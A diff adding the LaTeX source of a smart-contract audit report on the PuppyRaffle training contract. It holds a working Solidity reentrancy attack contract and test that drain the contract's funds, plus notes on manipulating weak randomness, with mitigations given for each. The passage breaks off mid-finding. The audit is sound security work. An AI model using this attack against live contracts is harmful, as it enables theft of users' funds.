@@ -1,0 +1,1547 @@
+%%
+% Copyright (c) 2017 - 2023, Pascal Wagler;
+% Copyright (c) 2014 - 2023, John MacFarlane
+%
+% All rights reserved.
+%
+% Redistribution and use in source and binary forms, with or without
+% modification, are permitted provided that the following conditions
+% are met:
+%
+% - Redistributions of source code must retain the above copyright
+% notice, this list of conditions and the following disclaimer.
+%
+% - Redistributions in binary form must reproduce the above copyright
+% notice, this list of conditions and the following disclaimer in the
+% documentation and/or other materials provided with the distribution.
+%
+% - Neither the name of John MacFarlane nor the names of other
+% contributors may be used to endorse or promote products derived
+% from this software without specific prior written permission.
+%
+% THIS SOFTWARE IS PROVIDED BY THE COPYRIGHT HOLDERS AND CONTRIBUTORS
+% "AS IS" AND ANY EXPRESS OR IMPLIED WARRANTIES, INCLUDING, BUT NOT
+% LIMITED TO, THE IMPLIED WARRANTIES OF MERCHANTABILITY AND FITNESS
+% FOR A PARTICULAR PURPOSE ARE DISCLAIMED. IN NO EVENT SHALL THE
+% COPYRIGHT OWNER OR CONTRIBUTORS BE LIABLE FOR ANY DIRECT, INDIRECT,
+% INCIDENTAL, SPECIAL, EXEMPLARY, OR CONSEQUENTIAL DAMAGES (INCLUDING,
+% BUT NOT LIMITED TO, PROCUREMENT OF SUBSTITUTE GOODS OR SERVICES;
+% LOSS OF USE, DATA, OR PROFITS; OR BUSINESS INTERRUPTION) HOWEVER
+% CAUSED AND ON ANY THEORY OF LIABILITY, WHETHER IN CONTRACT, STRICT
+% LIABILITY, OR TORT (INCLUDING NEGLIGENCE OR OTHERWISE) ARISING IN
+% ANY WAY OUT OF THE USE OF THIS SOFTWARE, EVEN IF ADVISED OF THE
+% POSSIBILITY OF SUCH DAMAGE.
+%%
+
+%%
+% This is the Eisvogel pandoc LaTeX template.
+%
+% For usage information and examples visit the official GitHub page:
+% https://github.com/Wandmalfarbe/pandoc-latex-template
+%%
+
+% Options for packages loaded elsewhere
+\PassOptionsToPackage{unicode}{hyperref}
+\PassOptionsToPackage{hyphens}{url}
+\PassOptionsToPackage{dvipsnames,svgnames,x11names,table}{xcolor}
+%
+\documentclass[
+  paper=a4,
+  ,captions=tableheading
+]{scrartcl}
+\usepackage{amsmath,amssymb}
+% Use setspace anyway because we change the default line spacing.
+% The spacing is changed early to affect the titlepage and the TOC.
+\usepackage{setspace}
+\setstretch{1.2}
+\usepackage{iftex}
+\ifPDFTeX
+  \usepackage[T1]{fontenc}
+  \usepackage[utf8]{inputenc}
+  \usepackage{textcomp} % provide euro and other symbols
+\else % if luatex or xetex
+  \usepackage{unicode-math} % this also loads fontspec
+  \defaultfontfeatures{Scale=MatchLowercase}
+  \defaultfontfeatures[\rmfamily]{Ligatures=TeX,Scale=1}
+\fi
+\usepackage{lmodern}
+\ifPDFTeX\else
+  % xetex/luatex font selection
+\fi
+% Use upquote if available, for straight quotes in verbatim environments
+\IfFileExists{upquote.sty}{\usepackage{upquote}}{}
+\IfFileExists{microtype.sty}{% use microtype if available
+  \usepackage[]{microtype}
+  \UseMicrotypeSet[protrusion]{basicmath} % disable protrusion for tt fonts
+}{}
+\makeatletter
+\@ifundefined{KOMAClassName}{% if non-KOMA class
+  \IfFileExists{parskip.sty}{%
+    \usepackage{parskip}
+  }{% else
+    \setlength{\parindent}{0pt}
+    \setlength{\parskip}{6pt plus 2pt minus 1pt}}
+}{% if KOMA class
+  \KOMAoptions{parskip=half}}
+\makeatother
+\usepackage{xcolor}
+\definecolor{default-linkcolor}{HTML}{A50000}
+\definecolor{default-filecolor}{HTML}{A50000}
+\definecolor{default-citecolor}{HTML}{4077C0}
+\definecolor{default-urlcolor}{HTML}{4077C0}
+\usepackage[margin=2.5cm,includehead=true,includefoot=true,centering,]{geometry}
+\usepackage{listings}
+\newcommand{\passthrough}[1]{#1}
+\lstset{defaultdialect=[5.3]Lua}
+\lstset{defaultdialect=[x86masm]Assembler}
+\usepackage{longtable,booktabs,array}
+\usepackage{calc} % for calculating minipage widths
+% Correct order of tables after \paragraph or \subparagraph
+\usepackage{etoolbox}
+\makeatletter
+\patchcmd\longtable{\par}{\if@noskipsec\mbox{}\fi\par}{}{}
+\makeatother
+% Allow footnotes in longtable head/foot
+\IfFileExists{footnotehyper.sty}{\usepackage{footnotehyper}}{\usepackage{footnote}}
+\makesavenoteenv{longtable}
+% add backlinks to footnote references, cf. https://tex.stackexchange.com/questions/302266/make-footnote-clickable-both-ways
+\usepackage{footnotebackref}
+\setlength{\emergencystretch}{3em} % prevent overfull lines
+\providecommand{\tightlist}{%
+  \setlength{\itemsep}{0pt}\setlength{\parskip}{0pt}}
+\setcounter{secnumdepth}{-\maxdimen} % remove section numbering
+\usepackage{titling}
+\usepackage{graphicx}
+\ifLuaTeX
+  \usepackage{selnolig}  % disable illegal ligatures
+\fi
+\IfFileExists{bookmark.sty}{\usepackage{bookmark}}{\usepackage{hyperref}}
+\IfFileExists{xurl.sty}{\usepackage{xurl}}{} % add URL line breaks if available
+\urlstyle{same}
+\hypersetup{
+  pdftitle={Protocol Audit Report},
+  pdfauthor={Alqasem Hasan},
+  hidelinks,
+  breaklinks=true,
+  pdfcreator={LaTeX via pandoc with the Eisvogel template}}
+\title{Protocol Audit Report}
+\author{Alqasem Hasan}
+\date{August 18, 2025}
+
+
+
+%%
+%% added
+%%
+
+
+%
+% for the background color of the title page
+%
+
+%
+% break urls
+%
+\PassOptionsToPackage{hyphens}{url}
+
+%
+% When using babel or polyglossia with biblatex, loading csquotes is recommended
+% to ensure that quoted texts are typeset according to the rules of your main language.
+%
+\usepackage{csquotes}
+
+%
+% captions
+%
+\definecolor{caption-color}{HTML}{777777}
+\usepackage[font={stretch=1.2}, textfont={color=caption-color}, position=top, skip=4mm, labelfont=bf, singlelinecheck=false, justification=raggedright]{caption}
+\setcapindent{0em}
+
+%
+% blockquote
+%
+\definecolor{blockquote-border}{RGB}{221,221,221}
+\definecolor{blockquote-text}{RGB}{119,119,119}
+\usepackage{mdframed}
+\newmdenv[rightline=false,bottomline=false,topline=false,linewidth=3pt,linecolor=blockquote-border,skipabove=\parskip]{customblockquote}
+\renewenvironment{quote}{\begin{customblockquote}\list{}{\rightmargin=0em\leftmargin=0em}%
+\item\relax\color{blockquote-text}\ignorespaces}{\unskip\unskip\endlist\end{customblockquote}}
+
+%
+% Source Sans Pro as the de­fault font fam­ily
+% Source Code Pro for monospace text
+%
+% 'default' option sets the default
+% font family to Source Sans Pro, not \sfdefault.
+%
+\ifnum 0\ifxetex 1\fi\ifluatex 1\fi=0 % if pdftex
+    \usepackage[default]{sourcesanspro}
+  \usepackage{sourcecodepro}
+  \else % if not pdftex
+    \usepackage[default]{sourcesanspro}
+  \usepackage{sourcecodepro}
+
+  % XeLaTeX specific adjustments for straight quotes: https://tex.stackexchange.com/a/354887
+  % This issue is already fixed (see https://github.com/silkeh/latex-sourcecodepro/pull/5) but the
+  % fix is still unreleased.
+  % TODO: Remove this workaround when the new version of sourcecodepro is released on CTAN.
+  \ifxetex
+    \makeatletter
+    \defaultfontfeatures[\ttfamily]
+      { Numbers   = \sourcecodepro@figurestyle,
+        Scale     = \SourceCodePro@scale,
+        Extension = .otf }
+    \setmonofont
+      [ UprightFont    = *-\sourcecodepro@regstyle,
+        ItalicFont     = *-\sourcecodepro@regstyle It,
+        BoldFont       = *-\sourcecodepro@boldstyle,
+        BoldItalicFont = *-\sourcecodepro@boldstyle It ]
+      {SourceCodePro}
+    \makeatother
+  \fi
+  \fi
+
+%
+% heading color
+%
+\definecolor{heading-color}{RGB}{40,40,40}
+\addtokomafont{section}{\color{heading-color}}
+% When using the classes report, scrreprt, book,
+% scrbook or memoir, uncomment the following line.
+%\addtokomafont{chapter}{\color{heading-color}}
+
+%
+% variables for title, author and date
+%
+\usepackage{titling}
+\title{Protocol Audit Report}
+\author{Alqasem Hasan}
+\date{August 18, 2025}
+
+%
+% tables
+%
+
+\definecolor{table-row-color}{HTML}{F5F5F5}
+\definecolor{table-rule-color}{HTML}{999999}
+
+%\arrayrulecolor{black!40}
+\arrayrulecolor{table-rule-color}     % color of \toprule, \midrule, \bottomrule
+\setlength\heavyrulewidth{0.3ex}      % thickness of \toprule, \bottomrule
+\renewcommand{\arraystretch}{1.3}     % spacing (padding)
+
+
+%
+% remove paragraph indention
+%
+\setlength{\parindent}{0pt}
+\setlength{\parskip}{6pt plus 2pt minus 1pt}
+\setlength{\emergencystretch}{3em}  % prevent overfull lines
+
+%
+%
+% Listings
+%
+%
+
+
+%
+% general listing colors
+%
+\definecolor{listing-background}{HTML}{F7F7F7}
+\definecolor{listing-rule}{HTML}{B3B2B3}
+\definecolor{listing-numbers}{HTML}{B3B2B3}
+\definecolor{listing-text-color}{HTML}{000000}
+\definecolor{listing-keyword}{HTML}{435489}
+\definecolor{listing-keyword-2}{HTML}{1284CA} % additional keywords
+\definecolor{listing-keyword-3}{HTML}{9137CB} % additional keywords
+\definecolor{listing-identifier}{HTML}{435489}
+\definecolor{listing-string}{HTML}{00999A}
+\definecolor{listing-comment}{HTML}{8E8E8E}
+
+\lstdefinestyle{eisvogel_listing_style}{
+  language         = java,
+  numbers          = left,
+  xleftmargin      = 2.7em,
+  framexleftmargin = 2.5em,
+  backgroundcolor  = \color{listing-background},
+  basicstyle       = \color{listing-text-color}\linespread{1.0}%
+                      \lst@ifdisplaystyle%
+                      \small%
+                      \fi\ttfamily{},
+  breaklines       = true,
+  frame            = single,
+  framesep         = 0.19em,
+  rulecolor        = \color{listing-rule},
+  frameround       = ffff,
+  tabsize          = 4,
+  numberstyle      = \color{listing-numbers},
+  aboveskip        = 1.0em,
+  belowskip        = 0.1em,
+  abovecaptionskip = 0em,
+  belowcaptionskip = 1.0em,
+  keywordstyle     = {\color{listing-keyword}\bfseries},
+  keywordstyle     = {[2]\color{listing-keyword-2}\bfseries},
+  keywordstyle     = {[3]\color{listing-keyword-3}\bfseries\itshape},
+  sensitive        = true,
+  identifierstyle  = \color{listing-identifier},
+  commentstyle     = \color{listing-comment},
+  stringstyle      = \color{listing-string},
+  showstringspaces = false,
+  escapeinside     = {/*@}{@*/}, % Allow LaTeX inside these special comments
+  literate         =
+  {á}{{\'a}}1 {é}{{\'e}}1 {í}{{\'i}}1 {ó}{{\'o}}1 {ú}{{\'u}}1
+  {Á}{{\'A}}1 {É}{{\'E}}1 {Í}{{\'I}}1 {Ó}{{\'O}}1 {Ú}{{\'U}}1
+  {à}{{\`a}}1 {è}{{\'e}}1 {ì}{{\`i}}1 {ò}{{\`o}}1 {ù}{{\`u}}1
+  {À}{{\`A}}1 {È}{{\'E}}1 {Ì}{{\`I}}1 {Ò}{{\`O}}1 {Ù}{{\`U}}1
+  {ä}{{\"a}}1 {ë}{{\"e}}1 {ï}{{\"i}}1 {ö}{{\"o}}1 {ü}{{\"u}}1
+  {Ä}{{\"A}}1 {Ë}{{\"E}}1 {Ï}{{\"I}}1 {Ö}{{\"O}}1 {Ü}{{\"U}}1
+  {â}{{\^a}}1 {ê}{{\^e}}1 {î}{{\^i}}1 {ô}{{\^o}}1 {û}{{\^u}}1
+  {Â}{{\^A}}1 {Ê}{{\^E}}1 {Î}{{\^I}}1 {Ô}{{\^O}}1 {Û}{{\^U}}1
+  {œ}{{\oe}}1 {Œ}{{\OE}}1 {æ}{{\ae}}1 {Æ}{{\AE}}1 {ß}{{\ss}}1
+  {ç}{{\c c}}1 {Ç}{{\c C}}1 {ø}{{\o}}1 {å}{{\r a}}1 {Å}{{\r A}}1
+  {€}{{\EUR}}1 {£}{{\pounds}}1 {«}{{\guillemotleft}}1
+  {»}{{\guillemotright}}1 {ñ}{{\~n}}1 {Ñ}{{\~N}}1 {¿}{{?`}}1
+  {…}{{\ldots}}1 {≥}{{>=}}1 {≤}{{<=}}1 {„}{{\glqq}}1 {“}{{\grqq}}1
+  {”}{{''}}1
+}
+\lstset{style=eisvogel_listing_style}
+
+%
+% Java (Java SE 12, 2019-06-22)
+%
+\lstdefinelanguage{Java}{
+  morekeywords={
+    % normal keywords (without data types)
+    abstract,assert,break,case,catch,class,continue,default,
+    do,else,enum,exports,extends,final,finally,for,if,implements,
+    import,instanceof,interface,module,native,new,package,private,
+    protected,public,requires,return,static,strictfp,super,switch,
+    synchronized,this,throw,throws,transient,try,volatile,while,
+    % var is an identifier
+    var
+  },
+  morekeywords={[2] % data types
+    % primitive data types
+    boolean,byte,char,double,float,int,long,short,
+    % String
+    String,
+    % primitive wrapper types
+    Boolean,Byte,Character,Double,Float,Integer,Long,Short
+    % number types
+    Number,AtomicInteger,AtomicLong,BigDecimal,BigInteger,DoubleAccumulator,DoubleAdder,LongAccumulator,LongAdder,Short,
+    % other
+    Object,Void,void
+  },
+  morekeywords={[3] % literals
+    % reserved words for literal values
+    null,true,false,
+  },
+  sensitive,
+  morecomment  = [l]//,
+  morecomment  = [s]{/*}{*/},
+  morecomment  = [s]{/**}{*/},
+  morestring   = [b]",
+  morestring   = [b]',
+}
+
+\lstdefinelanguage{XML}{
+  morestring      = [b]",
+  moredelim       = [s][\bfseries\color{listing-keyword}]{<}{\ },
+  moredelim       = [s][\bfseries\color{listing-keyword}]{</}{>},
+  moredelim       = [l][\bfseries\color{listing-keyword}]{/>},
+  moredelim       = [l][\bfseries\color{listing-keyword}]{>},
+  morecomment     = [s]{<?}{?>},
+  morecomment     = [s]{<!--}{-->},
+  commentstyle    = \color{listing-comment},
+  stringstyle     = \color{listing-string},
+  identifierstyle = \color{listing-identifier}
+}
+
+%
+% header and footer
+%
+\usepackage[headsepline,footsepline]{scrlayer-scrpage}
+
+\newpairofpagestyles{eisvogel-header-footer}{
+  \clearpairofpagestyles
+  \ihead*{Protocol Audit Report}
+  \chead*{}
+  \ohead*{August 18, 2025}
+  \ifoot*{Alqasem Hasan}
+  \cfoot*{}
+  \ofoot*{\thepage}
+  \addtokomafont{pageheadfoot}{\upshape}
+}
+\pagestyle{eisvogel-header-footer}
+
+
+
+%%
+%% end added
+%%
+
+\begin{document}
+
+%%
+%% begin titlepage
+%%
+
+%%
+%% end titlepage
+%%
+
+% \maketitle
+
+
+\begin{titlepage}
+\centering
+\begin{figure}[h]
+\centering
+\includegraphics[width=0.5\textwidth]{logo.pdf}
+\end{figure}
+\vspace\*{2cm}
+{\Huge\bfseries PuppyRaffle Audit Report\par}  
+ \vspace{1cm}
+{\Large Version 1.0\par}
+\vspace{2cm}
+{\Large\itshape Cyfrin.io\par}
+\vfill
+{\large \today\par}
+\end{titlepage}
+
+\maketitle
+
+Prepared by:
+\href{https://www.linkedin.com/in/alqasem-hasan-154348345/}{Alqasem
+Hasan} Lead Auditors:
+
+\begin{itemize}
+\tightlist
+\item
+  Alqasem Hasan
+\end{itemize}
+
+\hypertarget{table-of-contents}{%
+\section{Table of Contents}\label{table-of-contents}}
+
+\begin{itemize}
+\tightlist
+\item
+  \protect\hyperlink{table-of-contents}{Table of Contents}
+\item
+  \protect\hyperlink{protocol-summary}{Protocol Summary}
+\item
+  \protect\hyperlink{disclaimer}{Disclaimer}
+\item
+  \protect\hyperlink{risk-classification}{Risk Classification}
+\item
+  \protect\hyperlink{audit-details}{Audit Details}
+
+  \begin{itemize}
+  \tightlist
+  \item
+    \protect\hyperlink{scope}{Scope}
+  \item
+    \protect\hyperlink{roles}{Roles}
+  \end{itemize}
+\item
+  \protect\hyperlink{executive-summary}{Executive Summary}
+
+  \begin{itemize}
+  \tightlist
+  \item
+    \protect\hyperlink{issues-found}{Issues found}
+  \item
+    \protect\hyperlink{issues-found-1}{Issues found}
+  \end{itemize}
+\item
+  \protect\hyperlink{findings}{Findings}
+
+  \begin{itemize}
+  \tightlist
+  \item
+    \protect\hyperlink{high}{High}
+
+    \begin{itemize}
+    \tightlist
+    \item
+      \protect\hyperlink{h-1-reentrancy-attack-in-puppyrafflerefund-function-allows-someone-to-drain-the-contract-of-funds}{{[}H-1{]}
+      Reentrancy attack in \passthrough{\lstinline!PuppyRaffle::refund!}
+      function allows someone to drain the contract of funds.}
+    \item
+      \protect\hyperlink{h-2-weak-randomness-in-puppyraffleselectwinner-allows-users-to-influence-or-predict-the-winner-and-influence-or-predict-the-winner-puppy}{{[}H-2{]}
+      Weak randomness in
+      \passthrough{\lstinline!PuppyRaffle::selectWinner!} allows users
+      to influence or predict the winner and influence or predict the
+      winner puppy}
+    \item
+      \protect\hyperlink{h-3-integer-overflow-of-puppyraffletotalfees-loses-fees}{{[}H-3{]}
+      Integer overflow of
+      \passthrough{\lstinline!PuppyRaffle::totalFees!} loses fees}
+    \end{itemize}
+  \item
+    \protect\hyperlink{medium}{Medium}
+
+    \begin{itemize}
+    \tightlist
+    \item
+      \protect\hyperlink{m-1-in-the-puppyraffleenterraffle-function-due-to-looping-over-the-unbounded-array-players-there-is-a-risk-of-denial-of-service-attack}{{[}M-1{]}
+      In the \passthrough{\lstinline!PuppyRaffle::enterRaffle!}
+      function, due to looping over the unbounded array players, there
+      is a risk of denial of service attack.}
+    \item
+      \protect\hyperlink{m-2-typecasting-from-uint256-to-uint64-in-puppyraffleselectwinner-may-lead-to-overflow-and-incorrect-fee-calculation}{{[}M-2{]}
+      Typecasting from uint256 to uint64 in PuppyRaffle.selectWinner()
+      May Lead to Overflow and Incorrect Fee Calculation}
+    \item
+      \protect\hyperlink{m-3-smart-contract-wallets-raffle-winners-without-a-receive-or-a-fallback-function-will-block-the-start-of-a-new-contest}{{[}M-3{]}
+      Smart contract wallets raffle winners without a
+      \passthrough{\lstinline!receive!} or a
+      \passthrough{\lstinline!fallback!} function will block the start
+      of a new contest}
+    \end{itemize}
+  \item
+    \protect\hyperlink{low}{Low}
+
+    \begin{itemize}
+    \tightlist
+    \item
+      \protect\hyperlink{l-1-puppyrafflegetactiveplayerindex-returns-0-for-non-existent-players-and-for-players-at-index-0-causing-the-player-at-index-0-to-think-they-are-not-in-the-raffle}{{[}L-1{]}
+      \passthrough{\lstinline!PuppyRaffle::getActivePlayerIndex!}
+      returns 0 for non-existent players and for players at index 0,
+      causing the player at index 0 to think they are not in the
+      raffle.}
+    \end{itemize}
+  \item
+    \protect\hyperlink{gas}{Gas}
+
+    \begin{itemize}
+    \tightlist
+    \item
+      \protect\hyperlink{g-1-unchanged-state-variables-should-be-declared-constant-or-immutable}{{[}G-1{]}
+      Unchanged state variables should be declared constant or
+      immutable}
+    \item
+      \protect\hyperlink{g-2-storage-variables-in-a-loop-should-be-cached}{{[}G-2{]}
+      Storage variables in a loop should be cached}
+    \end{itemize}
+  \item
+    \protect\hyperlink{informationalnon-crits}{Informational/Non-Crits}
+
+    \begin{itemize}
+    \tightlist
+    \item
+      \protect\hyperlink{i-1-solidity-pragma-should-be-specific-not-wide}{{[}I-1{]}:
+      Solidity pragma should be specific, not wide}
+    \item
+      \protect\hyperlink{i-2-using-an-outdates-version-of-solidity-is-risky}{{[}I-2{]}
+      Using an outdates version of Solidity is risky}
+    \item
+      \protect\hyperlink{i-3-missing-checks-for-address0-when-assigning-values-to-address-state-variables}{{[}I-3{]}
+      Missing checks for \passthrough{\lstinline!address(0)!} when
+      assigning values to address state variables}
+    \item
+      \protect\hyperlink{i-4-puppyraffleselectwinner-should-follow-cei-which-is-not-a-best-practice}{{[}I-4{]}
+      \passthrough{\lstinline!PuppyRaffle::selectWinner!} should follow
+      CEI, which is not a best practice}
+    \item
+      \protect\hyperlink{i-5-use-of-magic-numbers-is-discouraged}{{[}I-5{]}
+      Use of ``magic'' numbers is discouraged}
+    \item
+      \protect\hyperlink{i-6-state-changes-are-missing-events}{{[}I-6{]}
+      State changes are missing events}
+    \item
+      \protect\hyperlink{i-7-puppyraffle_isactiveplayer-is-never-used-and-should-be-removed}{{[}I-7{]}
+      \passthrough{\lstinline!PuppyRaffle::\_isActivePlayer!} is never
+      used and should be removed}
+    \end{itemize}
+  \end{itemize}
+\item
+  \protect\hyperlink{additional-findings-not-taught-in-the-course-yet}{Additional
+  Findings not taught in the course yet}
+
+  \begin{itemize}
+  \tightlist
+  \item
+    \protect\hyperlink{mev}{MEV}
+  \end{itemize}
+\end{itemize}
+
+\hypertarget{protocol-summary}{%
+\section{Protocol Summary}\label{protocol-summary}}
+
+This project is to enter a raffle to win a cute dog NFT. The protocol
+should do the following:
+
+\begin{enumerate}
+\def\labelenumi{\arabic{enumi}.}
+\tightlist
+\item
+  Call the \passthrough{\lstinline!enterRaffle!} function with the
+  following parameters:
+
+  \begin{enumerate}
+  \def\labelenumii{\arabic{enumii}.}
+  \tightlist
+  \item
+    \passthrough{\lstinline!address[] participants!}: A list of
+    addresses that enter. You can use this to enter yourself multiple
+    times, or yourself and a group of your friends.
+  \end{enumerate}
+\item
+  Duplicate addresses are not allowed
+\item
+  Users are allowed to get a refund of their ticket \&
+  \passthrough{\lstinline!value!} if they call the
+  \passthrough{\lstinline!refund!} function
+\item
+  Every X seconds, the raffle will be able to draw a winner and be
+  minted a random puppy
+\item
+  The owner of the protocol will set a feeAddress to take a cut of the
+  \passthrough{\lstinline!value!}, and the rest of the funds will be
+  sent to the winner of the puppy.
+\end{enumerate}
+
+\hypertarget{disclaimer}{%
+\section{Disclaimer}\label{disclaimer}}
+
+The Alqasem team makes all effort to find as many vulnerabilities in the
+code in the given time period, but holds no responsibilities for the
+findings provided in this document. A security audit by the team is not
+an endorsement of the underlying business or product. The audit was
+time-boxed and the review of the code was solely on the security aspects
+of the Solidity implementation of the contracts.
+
+\hypertarget{risk-classification}{%
+\section{Risk Classification}\label{risk-classification}}
+
+\begin{longtable}[]{@{}lllll@{}}
+\toprule\noalign{}
+& & Impact & & \\
+\midrule\noalign{}
+\endhead
+\bottomrule\noalign{}
+\endlastfoot
+& & High & Medium & Low \\
+& High & H & H/M & M \\
+Likelihood & Medium & H/M & M & M/L \\
+& Low & M & M/L & L \\
+\end{longtable}
+
+We use the
+\href{https://docs.codehawks.com/hawks-auditors/how-to-evaluate-a-finding-severity}{CodeHawks}
+severity matrix to determine severity. See the documentation for more
+details.
+
+\hypertarget{audit-details}{%
+\section{Audit Details}\label{audit-details}}
+
+\begin{itemize}
+\tightlist
+\item
+  Commit Hash: 2a47715b30cf11ca82db148704e67652ad679cd8
+\end{itemize}
+
+\hypertarget{scope}{%
+\subsection{Scope}\label{scope}}
+
+\begin{lstlisting}
+./src/
+#-- PuppyRaffle.sol
+\end{lstlisting}
+
+\hypertarget{roles}{%
+\subsection{Roles}\label{roles}}
+
+Owner - Deployer of the protocol, has the power to change the wallet
+address to which fees are sent through the
+\passthrough{\lstinline!changeFeeAddress!} function. Player -
+Participant of the raffle, has the power to enter the raffle with the
+\passthrough{\lstinline!enterRaffle!} function and refund value through
+\passthrough{\lstinline!refund!} function.
+
+\hypertarget{executive-summary}{%
+\section{Executive Summary}\label{executive-summary}}
+
+I loved auditing this codebase. Patrick is such a sigma boy at writing
+intentionally bad code.
+
+\hypertarget{issues-found}{%
+\subsection{Issues found}\label{issues-found}}
+
+\hypertarget{issues-found-1}{%
+\subsection{Issues found}\label{issues-found-1}}
+
+\begin{longtable}[]{@{}ll@{}}
+\toprule\noalign{}
+Severity & Number of issues found \\
+\midrule\noalign{}
+\endhead
+\bottomrule\noalign{}
+\endlastfoot
+High & 3 \\
+Medium & 3 \\
+Low & 1 \\
+Info & 7 \\
+Gas & 2 \\
+Total & 16 \\
+\end{longtable}
+
+\hypertarget{findings}{%
+\section{Findings}\label{findings}}
+
+\hypertarget{high}{%
+\subsection{High}\label{high}}
+
+\hypertarget{h-1-reentrancy-attack-in-puppyrafflerefund-function-allows-someone-to-drain-the-contract-of-funds.}{%
+\subsubsection{\texorpdfstring{{[}H-1{]} Reentrancy attack in
+\texttt{PuppyRaffle::refund} function allows someone to drain the
+contract of
+funds.}{{[}H-1{]} Reentrancy attack in PuppyRaffle::refund function allows someone to drain the contract of funds.}}\label{h-1-reentrancy-attack-in-puppyrafflerefund-function-allows-someone-to-drain-the-contract-of-funds.}}
+
+\textbf{Description:} The \passthrough{\lstinline!PuppyRaffle::refund!}
+function does not follow CEI (Checks-Effects-Interactions) and as a
+result, enables participants to drain the contract balance.
+
+In the \passthrough{\lstinline!PuppyRaffle::refund!} function, we first
+make an external call to the \passthrough{\lstinline!msg.sender!}
+address and only after making the external call do we update the
+\passthrough{\lstinline!PuppyRaffle::players!} array.
+
+\begin{lstlisting}
+    function refund(uint256 playerIndex) public {
+        address playerAddress = players[playerIndex];
+        require(playerAddress == msg.sender, "PuppyRaffle: Only the player can refund");
+        require(playerAddress != address(0), "PuppyRaffle: Player already refunded, or is not active");
+
+@>        payable(msg.sender).sendValue(entranceFee);
+@>        players[playerIndex] = address(0);
+
+        emit RaffleRefunded(playerAddress);
+    }
+\end{lstlisting}
+
+A player who has entered the raffle could have a
+\passthrough{\lstinline!fallback!}/\passthrough{\lstinline!receive!}
+function that calls \passthrough{\lstinline!PuppyRaffle::refund!}
+function again and claim another refund. They could continue the cycle
+till the contract is drained of funds.
+
+\textbf{Impact:} All fees paid by the raffle contract could be stolen by
+the maalicous participant.
+
+\textbf{Proof of Concept:}
+
+\begin{enumerate}
+\def\labelenumi{\arabic{enumi}.}
+\tightlist
+\item
+  User enters the raffle
+\item
+  Attacker sets up a contract with a \passthrough{\lstinline!fallback!}
+  function that calls \passthrough{\lstinline!PuppyRaffle::refund!}
+\item
+  Attacker enters the raffle
+\item
+  Attacker calls \passthrough{\lstinline!PuppyRaffle::refund!} from
+  their attack contract, draining the contract balance.
+\end{enumerate}
+
+\textbf{Proof of Code}
+
+Code
+
+Place the following into \passthrough{\lstinline!PuppyRaffleTest.t.sol!}
+
+\begin{lstlisting}
+function test_Reentrancy_refund() public {
+        address[] memory players = new address[](4);
+        players[0] = playerOne;
+        players[1] = playerTwo;
+        players[2] = playerThree;
+        players[3] = playerFour;
+        puppyRaffle.enterRaffle{value: entranceFee * 4}(players);
+
+        ReentrancyAttack reentrancyAttacker = new ReentrancyAttack(puppyRaffle);
+        address attackUser = makeAddr("attackUser");
+        vm.deal(attackUser, 1 ether);
+
+        uint256 balanceBefore = address(reentrancyAttacker).balance;
+        uint256 startingContractBalance = address(puppyRaffle).balance;
+        // attack
+        vm.prank(attackUser);
+        reentrancyAttacker.attack{value: entranceFee}();
+
+        console.log("Starting attacker contract balance :", balanceBefore);
+        console.log("Starting contract balance :", startingContractBalance);
+
+        uint256 balanceAfter = address(reentrancyAttacker).balance;
+        console.log("Balance of reentrancy attack after:", balanceAfter);
+        console.log("Balance of puppy raffle after:", address(puppyRaffle).balance);
+    }
+\end{lstlisting}
+
+and this contract as well:
+
+\begin{lstlisting}
+contract ReentrancyAttack {
+    PuppyRaffle public puppyRaffle;
+    uint256 entranceFee;
+    uint256 attackerIndex;
+
+    constructor(PuppyRaffle _puppyRaffle) {
+        puppyRaffle = _puppyRaffle;
+        entranceFee = puppyRaffle.entranceFee();
+        attackerIndex = puppyRaffle.getActivePlayerIndex(address(this));
+    }
+
+    function attack() public payable {
+        address[] memory players = new address[](1);
+        players[0] = address(this);
+        puppyRaffle.enterRaffle{value: entranceFee}(players);
+        attackerIndex = puppyRaffle.getActivePlayerIndex(address(this));
+        puppyRaffle.refund(attackerIndex);
+    }
+
+    receive() external payable {
+        if (address(puppyRaffle).balance >= entranceFee) {
+            puppyRaffle.refund(attackerIndex);
+        }
+    }
+}
+\end{lstlisting}
+
+\textbf{Recommended Mitigation:} To prevent this, we should have the
+\passthrough{\lstinline!PuppyRaffle:refund!} function update the
+\passthrough{\lstinline!players!} array before making the external call.
+Additionally, we should move the event emission up as well.
+
+\begin{lstlisting}
+ function refund(uint256 playerIndex) public {
+        address playerAddress = players[playerIndex];
+        require(playerAddress == msg.sender, "PuppyRaffle: Only the player can refund");
+        require(playerAddress != address(0), "PuppyRaffle: Player already refunded, or is not active");
++       players[playerIndex] = address(0);
++       emit RaffleRefunded(playerAddress);
+        payable(msg.sender).sendValue(entranceFee);
+-       players[playerIndex] = address(0);
+-       emit RaffleRefunded(playerAddress);
+    }
+\end{lstlisting}
+
+\hypertarget{h-2-weak-randomness-in-puppyraffleselectwinner-allows-users-to-influence-or-predict-the-winner-and-influence-or-predict-the-winner-puppy}{%
+\subsubsection{\texorpdfstring{{[}H-2{]} Weak randomness in
+\texttt{PuppyRaffle::selectWinner} allows users to influence or predict
+the winner and influence or predict the winner
+puppy}{{[}H-2{]} Weak randomness in PuppyRaffle::selectWinner allows users to influence or predict the winner and influence or predict the winner puppy}}\label{h-2-weak-randomness-in-puppyraffleselectwinner-allows-users-to-influence-or-predict-the-winner-and-influence-or-predict-the-winner-puppy}}
+
+\textbf{Description:} Hashing \passthrough{\lstinline!msg.sender!},
+\passthrough{\lstinline!block.timestamp!}, and
+\passthrough{\lstinline!block.difficulty!} together creates a
+predictable random number. A predictable random numnber is not a random
+number, and can be manipulated by miners to get the best NFT!
+
+\emph{Note:} This means users could front-run this function and call
+\passthrough{\lstinline!refund!} if they see they are not the winner.
+
+\textbf{Impact:} Any user can influence the winner of the raffle,
+winning the money and selecting the \passthrough{\lstinline!rarest!}
+puppy. Making the entire raffle useless if it becomes a gas war as to
+who wins the raffles.
+
+\textbf{Proof of Concept:}
+
+\begin{enumerate}
+\def\labelenumi{\arabic{enumi}.}
+\tightlist
+\item
+  Validators can know ahead of time the
+  \passthrough{\lstinline!block.timestamp!} and
+  \passthrough{\lstinline!block.difficulty!} and use that to predict
+  when/how to participate. See the
+  \href{https://soliditydeveloper.com/prevrandao}{solidity blog on
+  prevrando} was recently replaced with prevrandao.
+\item
+  User can mine/manipulate their \passthrough{\lstinline!msg.sender!}
+  value to result in their address being used to generate the winner!
+\item
+  Users can revert their \passthrough{\lstinline!selectWinner!}
+  transaction if they don't like the winner or resulting puppy.
+\end{enumerate}
+
+Using on-chain values as a randomness seed is a
